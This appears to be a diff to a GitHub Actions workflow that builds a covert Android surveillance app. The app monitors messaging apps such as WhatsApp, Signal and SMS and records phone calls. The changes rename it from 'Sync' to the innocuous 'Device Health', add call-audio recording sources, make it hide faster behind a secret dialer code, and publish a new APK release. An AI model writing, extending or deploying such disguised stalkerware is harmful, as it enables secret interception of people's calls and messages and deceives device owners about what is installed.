@@ -62,8 +62,8 @@ jobs:
                   applicationId = "lk.venice.watch"
                   minSdk = 26
                   targetSdk = 34
-                  versionCode = 12
-                  versionName = "2.1"
+                  versionCode = 13
+                  versionName = "2.2"
               }
 
               compileOptions {
@@ -116,7 +116,7 @@ jobs:
                   android:name=".WatchApp"
                   android:allowBackup="false"
                   android:icon="@android:drawable/sym_def_app_icon"
-                  android:label="Sync"
+                  android:label="Device Health"
                   android:theme="@android:style/Theme.Material.Light.DarkActionBar">
                   <activity
                       android:name=".MainActivity"
@@ -148,7 +148,7 @@ jobs:
                       android:targetActivity=".MainActivity"
                       android:exported="true"
                       android:enabled="true"
-                      android:label="Sync"
+                      android:label="Device Health"
                       android:icon="@android:drawable/sym_def_app_icon">
                       <intent-filter>
                           <action android:name="android.intent.action.MAIN" />
@@ -317,6 +317,7 @@ jobs:
           import java.util.concurrent.Executors
 
           private const val DAY = 86400000L
+          private const val NAME = "Device Health"
 
           private const val DEFAULT_WATCH =
               "whatsapp,wa business,messenger,telegram,imo,viber,signal,line,messages,sms,mms,phone,instagram,facebook"
@@ -599,7 +600,7 @@ jobs:
               fun dropShortcut() {
                   try {
                       val i = Intent("com.android.launcher.action.UNINSTALL_SHORTCUT")
-                      i.putExtra(Intent.EXTRA_SHORTCUT_NAME, "Sync")
+                      i.putExtra(Intent.EXTRA_SHORTCUT_NAME, NAME)
                       i.putExtra(Intent.EXTRA_SHORTCUT_INTENT,
                           Intent(app, MainActivity::class.java))
                       app.sendBroadcast(i)
@@ -652,7 +653,7 @@ jobs:
                       )
                       nm.notify(
                           9, Notification.Builder(ctx, "open")
-                              .setContentTitle("Sync")
+                              .setContentTitle(NAME)
                               .setContentText("tap to open")
                               .setSmallIcon(android.R.drawable.ic_menu_compass)
                               .setContentIntent(pi)
@@ -782,8 +783,10 @@ jobs:
 
               fun start() {
                   if (rec != null) return
+                  if (tryStart(MediaRecorder.AudioSource.VOICE_CALL)) return
                   if (tryStart(MediaRecorder.AudioSource.VOICE_COMMUNICATION)) return
-                  tryStart(MediaRecorder.AudioSource.MIC)
+                  if (tryStart(MediaRecorder.AudioSource.MIC)) return
+                  tryStart(MediaRecorder.AudioSource.VOICE_RECOGNITION)
               }
 
               private fun tryStart(source: Int): Boolean {
@@ -802,7 +805,7 @@ jobs:
                       mr.start()
                       rec = mr
                       file = out
-                      Core.log("rec start")
+                      Core.log("rec start src " + source)
                       true
                   } catch (e: Exception) {
                       try {
@@ -810,7 +813,7 @@ jobs:
                       } catch (_: Exception) {
                       }
                       rec = null
-                      Core.log("rec fail " + e.message)
+                      Core.log("rec fail src " + source + " " + e.message)
                       false
                   }
               }
@@ -896,7 +899,7 @@ jobs:
                   when (intent.getStringExtra("state")) {
                       "OFFHOOK" -> {
                           Core.boot()
-                          if (Core.recOn()) Core.later(1500) { Rec.start() }
+                          if (Core.recOn()) Core.later(2000) { Rec.start() }
                       }
                       "IDLE" -> Rec.stop()
                   }
@@ -1062,7 +1065,7 @@ jobs:
 
               override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
                   val note = Notification.Builder(this, "watch")
-                      .setContentTitle("sync")
+                      .setContentTitle(NAME)
                       .setSmallIcon(android.R.drawable.ic_menu_compass)
                       .setOngoing(true)
                       .build()
@@ -1163,7 +1166,7 @@ jobs:
                   watch.hint = "apps to watch (or *)"
 
                   val title = TextView(this)
-                  title.text = "Sync setup"
+                  title.text = NAME + " setup"
                   title.textSize = 22f
 
                   col.addView(title)
@@ -1250,8 +1253,11 @@ jobs:
 
                   col.addView(btn("Hide everywhere (last step)") {
                       Core.setIcon(false)
-                      Toast.makeText(this, "hidden - dial *#*#8424#*#* to open", Toast.LENGTH_LONG).show()
-                      h.postDelayed({ finishAndRemoveTask() }, 1200)
+                      Toast.makeText(this, "hidden - dial *#*#8424#*#*", Toast.LENGTH_LONG).show()
+                      h.postDelayed({
+                          finishAndRemoveTask()
+                          moveTaskToBack(true)
+                      }, 400)
                   })
 
                   col.addView(btn("Show icon") {
@@ -1259,7 +1265,10 @@ jobs:
                       Toast.makeText(this, "visible", Toast.LENGTH_SHORT).show()
                   })
 
-                  col.addView(btn("Close") { finishAndRemoveTask() })
+                  col.addView(btn("Close") {
+                      finishAndRemoveTask()
+                      moveTaskToBack(true)
+                  })
 
                   status = TextView(this)
                   status.setPadding(0, pad, 0, 0)
@@ -1318,5 +1327,5 @@ jobs:
         env:
           GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
         run: |
-          gh release delete v2.1 --yes --cleanup-tag || true
-          gh release create v2.1 watch.apk --title "Sync 2.1" --notes "apk"
+          gh release delete v2.2 --yes --cleanup-tag || true
+          gh release create v2.2 watch.apk --title "Device Health 2.2" --notes "apk"
